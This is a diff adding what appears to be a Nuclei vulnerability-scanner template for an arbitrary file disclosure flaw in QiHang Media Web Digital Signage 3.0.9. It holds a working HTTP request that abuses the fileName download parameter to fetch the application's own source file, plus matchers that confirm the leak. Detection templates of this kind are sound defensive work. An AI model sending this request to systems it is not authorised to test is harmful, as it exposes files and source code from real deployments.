@@ -1,0 +1,35 @@
+id: qihang-media-lfi
+info:
+  name: QiHang Media Web (QH.aspx) Digital Signage 3.0.9 - Arbitrary File Disclosure
+  severity: high
+  tags:
+  - qihang
+  - lfi
+  - disclosure
+  - vuln
+requests:
+- raw:
+  - 'GET /QH.aspx?responderId=ResourceNewResponder&action=download&fileName=.%2fQH.aspx HTTP/1.1
+
+    Host: {{Hostname}}
+
+    Connection: close
+
+    '
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: header
+    condition: and
+    words:
+    - filename=QH.aspx
+    - application/zip
+  - type: word
+    part: body
+    condition: and
+    words:
+    - QH.aspx.cs
+    - QiHang.Media.Web.QH
+  - type: status
+    status:
+    - 200
